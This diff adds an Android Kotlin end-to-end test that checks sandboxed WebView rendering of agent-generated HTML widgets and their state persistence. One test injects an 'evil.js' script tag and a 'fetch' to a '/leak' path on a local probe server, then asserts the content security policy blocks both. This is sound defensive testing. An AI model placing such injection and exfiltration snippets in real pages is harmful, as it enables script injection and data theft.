@@ -1,0 +1,407 @@
+package com.luckyagent.android.ui.components
+
+import android.graphics.Bitmap
+import android.view.View
+import android.view.ViewGroup
+import android.view.inspector.WindowInspector
+import android.webkit.WebView
+import androidx.compose.foundation.layout.Column
+import androidx.compose.foundation.layout.fillMaxSize
+import androidx.compose.foundation.layout.padding
+import androidx.compose.foundation.layout.safeDrawingPadding
+import androidx.compose.material3.Surface
+import androidx.compose.runtime.Composable
+import androidx.compose.runtime.getValue
+import androidx.compose.runtime.mutableStateOf
+import androidx.compose.runtime.setValue
+import androidx.compose.ui.Modifier
+import androidx.compose.ui.test.assertIsDisplayed
+import androidx.compose.ui.test.assertIsEnabled
+import androidx.compose.ui.test.assertIsNotEnabled
+import androidx.compose.ui.test.junit4.createComposeRule
+import androidx.compose.ui.test.onNodeWithText
+import androidx.compose.ui.unit.dp
+import androidx.test.ext.junit.runners.AndroidJUnit4
+import androidx.test.filters.SdkSuppress
+import androidx.test.platform.app.InstrumentationRegistry
+import com.luckyagent.android.data.openui.OpenUiAction
+import com.luckyagent.android.data.openui.OpenUiDelta
+import com.luckyagent.android.data.openui.asOpenUiDelta
+import com.luckyagent.android.data.openui.htmlSource
+import com.luckyagent.android.data.openui.mergePatch
+import com.luckyagent.android.ui.OpenUiWidgetStateStore
+import com.luckyagent.android.ui.theme.CloverTheme
+import kotlinx.serialization.json.Json
+import kotlinx.serialization.json.JsonArray
+import kotlinx.serialization.json.JsonObject
+import kotlinx.serialization.json.JsonPrimitive
+import kotlinx.serialization.json.jsonObject
+import okhttp3.HttpUrl.Companion.toHttpUrl
+import okhttp3.Interceptor
+import okhttp3.OkHttpClient
+import org.junit.Assert.assertEquals
+import org.junit.Assert.assertTrue
+import org.junit.Rule
+import org.junit.Test
+import org.junit.runner.RunWith
+import java.io.File
+import java.net.InetAddress
+import java.net.ServerSocket
+import java.net.SocketException
+import java.util.concurrent.CopyOnWriteArrayList
+import java.util.concurrent.CountDownLatch
+import java.util.concurrent.TimeUnit
+
+@RunWith(AndroidJUnit4::class)
+@SdkSuppress(minSdkVersion = 29)
+class OpenUiSandboxE2ETest {
+    private val fixtureJson = Json { ignoreUnknownKeys = true }
+
+    @get:Rule
+    val compose = createComposeRule()
+
+    @Test
+    fun teachingFixtureRendersWithZeroNetworkRequestsAndSavesStateAcrossUnmountRemount() {
+        val tree = loadFixtureDelta("01_teaching.json")
+        val store = OpenUiWidgetStateStore()
+        var active by mutableStateOf(true)
+        LocalProbeServer { "text/plain" to "blocked".toByteArray() }.use { probe ->
+            compose.setContent {
+                SandboxHost {
+                    OpenUiTree(
+                        tree = tree,
+                        interactive = true,
+                        onAction = { _, _ -> },
+                        active = active,
+                        readWidgetState = { id -> store.read("s1", tree.treeId, id) },
+                        writeWidgetState = { id, raw -> store.write("s1", tree.treeId, id, raw) },
+                    )
+                }
+            }
+            compose.onNodeWithText("二分查找边界实验室").assertIsDisplayed()
+            compose.onNodeWithText("解释 mid 取整").assertIsDisplayed()
+            compose.waitUntil(15_000) {
+                webView() != null && javascript("document.getElementById('status')?.textContent")?.contains("第 0 步") == true
+            }
+            javascript("document.getElementById('step-btn').click()")
+            compose.waitUntil(5_000) {
+                javascript("document.getElementById('status')?.textContent")?.contains("第 1 步") == true
+            }
+            waitForWebDraw()
+            screenshot("openui-01-teaching")
+
+            // Unmount (simulate LazyColumn scroll away) then remount
+            compose.runOnIdle { active = false }
+            compose.waitUntil(5_000) { webView() == null }
+            compose.runOnIdle { active = true }
+            compose.waitUntil(15_000) {
+                webView() != null && javascript("document.getElementById('status')?.textContent")?.contains("第 1 步") == true
+            }
+            assertEquals(0, probe.requestCount)
+        }
+    }
+
+    @Test
+    fun entertainmentWidgetEmitsStructuredActionAndQuickReplyConvergesWhenHistorical() {
+        val tree = loadFixtureDelta("02_entertainment.json")
+        val actions = CopyOnWriteArrayList<OpenUiAction>()
+        var isHistorical by mutableStateOf(false)
+        compose.setContent {
+            SandboxHost {
+                OpenUiTree(
+                    tree = tree,
+                    interactive = true,
+                    isHistoricalTurn = isHistorical,
+                    onAction = { _, _ -> },
+                    onStructuredAction = { action ->
+                        actions += action
+                        true
+                    },
+                )
+            }
+        }
+        compose.onNodeWithText("和弦节拍器").assertIsDisplayed()
+        compose.onNodeWithText("Lo-Fi 风格").assertIsDisplayed()
+        compose.waitUntil(15_000) {
+            webView() != null && javascript("document.getElementById('submit-beat') != null") == "true"
+        }
+        javascript("document.querySelector('[data-chord=Cmaj7]').click()")
+        javascript("document.getElementById('submit-beat').click()")
+        compose.waitUntil(5_000) { actions.isNotEmpty() }
+        assertEquals("chord_beat_pad", actions.single().widgetId)
+        assertEquals("Cmaj7", actions.single().values["chord"])
+        assertEquals("apply_groove", actions.single().operation)
+        assertEquals("\"Cmaj7\"", actions.single().payload?.jsonObject?.get("chord")?.toString())
+        screenshot("openui-02-entertainment")
+
+        compose.runOnIdle { isHistorical = true }
+        compose.onNodeWithText("Lo-Fi 风格").assertIsNotEnabled()
+    }
+
+    @Test
+    fun gameBoardPersistsMovesAcrossUnmountRemount() {
+        val tree = loadFixtureDelta("03_game.json")
+        val store = OpenUiWidgetStateStore()
+        var active by mutableStateOf(true)
+        compose.setContent {
+            SandboxHost {
+                OpenUiTree(
+                    tree = tree,
+                    interactive = true,
+                    onAction = { _, _ -> },
+                    active = active,
+                    readWidgetState = { id -> store.read("s1", tree.treeId, id) },
+                    writeWidgetState = { id, raw -> store.write("s1", tree.treeId, id, raw) },
+                )
+            }
+        }
+        compose.onNodeWithText("井字策略棋盘").assertIsDisplayed()
+        compose.waitUntil(15_000) {
+            webView() != null && javascript("document.getElementById('move-status')?.textContent")?.contains("已落子 1 步") == true
+        }
+        javascript("document.querySelector('#board button').click()")
+        compose.waitUntil(5_000) {
+            javascript("document.getElementById('move-status')?.textContent")?.contains("已落子 2 步") == true
+        }
+        screenshot("openui-03-game")
+
+        compose.runOnIdle { active = false }
+        compose.waitUntil(5_000) { webView() == null }
+        compose.runOnIdle { active = true }
+        compose.waitUntil(15_000) {
+            webView() != null && javascript("document.getElementById('move-status')?.textContent")?.contains("已落子 2 步") == true
+        }
+    }
+
+    @Test
+    fun novelAndDynamicLogicMultiRoundPatchSequencesUpdateLiveDomWithoutReloadAndConvergeActions() {
+        val novelFrames = loadFixtureFrames("04_novel.json")
+        val logicFrames = loadFixtureFrames("05_dynamic_logic.json")
+
+        var currentTree by mutableStateOf(novelFrames[0])
+        compose.setContent {
+            SandboxHost {
+                OpenUiTree(tree = currentTree, interactive = true, onAction = { _, _ -> })
+            }
+        }
+        compose.onNodeWithText("霓虹雨夜：第七区档案").assertIsDisplayed()
+        compose.onNodeWithText("骇入电网").assertIsEnabled()
+        compose.waitUntil(15_000) {
+            webView() != null && javascript("document.getElementById('act-badge')?.textContent")?.contains("第 1 幕") == true
+        }
+        javascript("window.__novelNoReload = 'ok'")
+        compose.runOnIdle { currentTree = currentTree.mergePatch(novelFrames[1]) }
+        compose.waitUntil(5_000) {
+            javascript("document.getElementById('act-badge')?.textContent")?.contains("第 2 幕") == true
+        }
+        assertEquals("\"ok\"", javascript("window.__novelNoReload"))
+        compose.onNodeWithText("✓ 骇入电网").assertIsDisplayed()
+        compose.onNodeWithText("✓ 骇入电网").assertIsNotEnabled()
+        screenshot("openui-04-novel")
+
+        // Now render multi-round 05_dynamic_logic sequence and verify 3 rounds without WebView reload
+        compose.runOnIdle { currentTree = logicFrames[0] }
+        compose.onNodeWithText("风控与优惠规则引擎").assertIsDisplayed()
+        compose.onNodeWithText("叠加会员券").assertIsEnabled()
+        compose.waitUntil(15_000) {
+            webView() != null && javascript("document.getElementById('pipeline-status')?.textContent")?.contains("阶段 1") == true
+        }
+        javascript("window.__logicNoReload = 'alive'")
+
+        compose.runOnIdle { currentTree = currentTree.mergePatch(logicFrames[1]) }
+        compose.waitUntil(5_000) {
+            javascript("document.getElementById('pipeline-status')?.textContent")?.contains("阶段 2") == true
+        }
+        assertEquals("\"alive\"", javascript("window.__logicNoReload"))
+
+        compose.runOnIdle { currentTree = currentTree.mergePatch(logicFrames[2]) }
+        compose.waitUntil(5_000) {
+            javascript("document.getElementById('pipeline-status')?.textContent")?.contains("阶段 3") == true
+        }
+        assertEquals("\"alive\"", javascript("window.__logicNoReload"))
+        compose.onNodeWithText("✓ 叠加会员券").assertIsDisplayed()
+        compose.onNodeWithText("✓ 叠加会员券").assertIsNotEnabled()
+        waitForWebDraw()
+        screenshot("openui-05-dynamic-logic")
+    }
+
+    @Test
+    fun externalImageFixtureBlocksLiveCspProbesEmitsAnnotationPayloadAndProxiesValidPng() {
+        LocalProbeServer { path ->
+            if (path.endsWith(".png")) "image/png" to pixel else "application/javascript" to "window.__pwned=true".toByteArray()
+        }.use { probe ->
+            val rawTree = loadFixtureDelta("06_external_image_annotation.json")
+            val origNode = rawTree.nodes.first()
+            val probedHtml = origNode.htmlSource() +
+                "<script src='${probe.base}/evil.js'></script><script>try{fetch('${probe.base}/leak')}catch(e){}</script>"
+            val probedProps = JsonObject(origNode.props + ("html" to JsonPrimitive(probedHtml)))
+            val probedTree = rawTree.copy(nodes = listOf(origNode.copy(props = probedProps)) + rawTree.nodes.drop(1))
+            val actions = CopyOnWriteArrayList<OpenUiAction>()
+
+            compose.setContent {
+                SandboxHost {
+                    OpenUiTree(
+                        tree = probedTree,
+                        interactive = true,
+                        onAction = { _, _ -> },
+                        onStructuredAction = { action ->
+                            actions += action
+                            true
+                        },
+                    )
+                }
+            }
+            compose.waitUntil(15_000) {
+                webView() != null && javascript("document.getElementById('pin-count')?.textContent")?.contains("0") == true
+            }
+            // Give the WebView a brief tick for any blocked async probe requests to settle, then assert 0 hits.
+            compose.waitForIdle()
+            assertEquals("null", javascript("String(window.__pwned || null)"))
+            assertEquals(0, probe.requestCount)
+            assertTrue(
+                javascript("document.getElementById('diagram')?.getAttribute('src')")?.contains("ext-img?url=") == true,
+            )
+
+            javascript("document.getElementById('submit-annotation').click()")
+            compose.waitUntil(5_000) { actions.isNotEmpty() }
+            assertEquals("annotate", actions.single().operation)
+            assertEquals("0.42", actions.single().payload?.jsonObject?.get("x")?.toString())
+            assertEquals("\"Gateway bottleneck\"", actions.single().payload?.jsonObject?.get("note")?.toString())
+
+            val proxyUrl = htmlExternalImageProxyUrl("https://cdn.example.test/ok.png")!!
+            assertEquals("https://cdn.example.test/ok.png", parseExternalImageProxyUrl(proxyUrl))
+            val probeHttpUrl = probe.base.toHttpUrl()
+            val testClient = OkHttpClient.Builder()
+                .followRedirects(false)
+                .followSslRedirects(false)
+                .addInterceptor(Interceptor { chain ->
+                    val original = chain.request()
+                    val redirected = original.url.newBuilder()
+                        .scheme(probeHttpUrl.scheme)
+                        .host(probeHttpUrl.host)
+                        .port(probeHttpUrl.port)
+                        .build()
+                    chain.proceed(original.newBuilder().url(redirected).build())
+                })
+                .build()
+            HtmlResourceLoader(emptyMap(), "", externalImageClient = testClient).use { loader ->
+                val res = loader.fetchExternalImage("https://cdn.example.test/ok.png")
+                assertEquals("image/png", res.mimeType)
+                assertEquals(pixel.size, res.bytes.size)
+                assertEquals(1, probe.requestCount)
+            }
+            screenshot("openui-06-annotation")
+        }
+    }
+
+    private fun loadFixtureDelta(name: String): OpenUiDelta {
+        val raw = InstrumentationRegistry.getInstrumentation().context.assets.open("openui_fixtures/$name")
+            .bufferedReader().use { it.readText() }
+        return requireNotNull(fixtureJson.parseToJsonElement(raw).asOpenUiDelta())
+    }
+
+    private fun loadFixtureFrames(name: String): List<OpenUiDelta> {
+        val raw = InstrumentationRegistry.getInstrumentation().context.assets.open("openui_fixtures/$name")
+            .bufferedReader().use { it.readText() }
+        val arr = fixtureJson.parseToJsonElement(raw).jsonObject["frames"] as JsonArray
+        return arr.mapNotNull { it.asOpenUiDelta() }
+    }
+
+    private val pixel
+        get() = android.util.Base64.decode(
+            "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR4nGP4DwQACfsD/fteaysAAAAASUVORK5CYII=",
+            android.util.Base64.DEFAULT,
+        )
+
+    private class LocalProbeServer(private val response: (String) -> Pair<String, ByteArray>?) : java.io.Closeable {
+        private val socket = ServerSocket(0, 8, InetAddress.getByName("127.0.0.1"))
+        val base = "http://127.0.0.1:${socket.localPort}"
+        @Volatile var requestCount = 0
+        private val thread = Thread {
+            try {
+                while (!socket.isClosed) socket.accept().use { client ->
+                    requestCount += 1
+                    client.soTimeout = 3000
+                    val reader = client.getInputStream().bufferedReader()
+                    val request = reader.readLine() ?: return@use
+                    var header = reader.readLine()
+                    while (!header.isNullOrEmpty()) header = reader.readLine()
+                    val path = android.net.Uri.parse(request.split(' ')[1]).path.orEmpty()
+                    val resource = response(path)
+                    val body = resource?.second ?: ByteArray(0)
+                    val status = if (resource == null) "404 Not Found" else "200 OK"
+                    val head = "HTTP/1.1 $status\r\nContent-Type: ${resource?.first ?: "text/plain"}\r\nContent-Length: ${body.size}\r\nConnection: close\r\n\r\n"
+                    client.getOutputStream().apply { write(head.toByteArray()); write(body); flush() }
+                }
+            } catch (_: SocketException) {
+            }
+        }.apply { isDaemon = true; start() }
+
+        override fun close() {
+            socket.close()
+            thread.join(1000)
+        }
+    }
+
+    @Composable
+    private fun SandboxHost(content: @Composable () -> Unit) {
+        CloverTheme {
+            Surface(Modifier.fillMaxSize()) {
+                Column(Modifier.fillMaxSize().safeDrawingPadding().padding(12.dp)) {
+                    content()
+                }
+            }
+        }
+    }
+
+    private fun waitForWebDraw() {
+        compose.waitForIdle()
+        val view = webView() ?: error("Missing WebView")
+        val latch = CountDownLatch(1)
+        InstrumentationRegistry.getInstrumentation().runOnMainSync {
+            view.postVisualStateCallback(1L, object : WebView.VisualStateCallback() {
+                override fun onComplete(requestId: Long) {
+                    view.postOnAnimation { latch.countDown() }
+                }
+            })
+        }
+        assertTrue(latch.await(5, TimeUnit.SECONDS))
+        InstrumentationRegistry.getInstrumentation().waitForIdleSync()
+    }
+
+    private fun webView(): WebView? {
+        var found: WebView? = null
+        InstrumentationRegistry.getInstrumentation().runOnMainSync {
+            fun visit(view: View): WebView? = if (view is WebView) view else if (view is ViewGroup) {
+                (0 until view.childCount).firstNotNullOfOrNull { visit(view.getChildAt(it)) }
+            } else null
+            found = WindowInspector.getGlobalWindowViews().firstNotNullOfOrNull { visit(it) }
+        }
+        return found
+    }
+
+    private fun javascript(script: String): String? {
+        val latch = CountDownLatch(1)
+        var result: String? = null
+        val view = webView()
+        InstrumentationRegistry.getInstrumentation().runOnMainSync {
+            view?.evaluateJavascript(script) {
+                result = it
+                latch.countDown()
+            } ?: latch.countDown()
+        }
+        assertTrue("WebView callback timeout", latch.await(5, TimeUnit.SECONDS))
+        return result
+    }
+
+    private fun screenshot(name: String) {
+        val instrumentation = InstrumentationRegistry.getInstrumentation()
+        val directory = InstrumentationRegistry.getArguments().getString("additionalTestOutputDir")
+            ?.let(::File) ?: instrumentation.targetContext.getExternalFilesDir(null)!!
+        directory.mkdirs()
+        val target = File(directory, "$name.png")
+        target.outputStream().use {
+            instrumentation.uiAutomation.takeScreenshot().compress(Bitmap.CompressFormat.PNG, 100, it)
+        }
+    }
+}
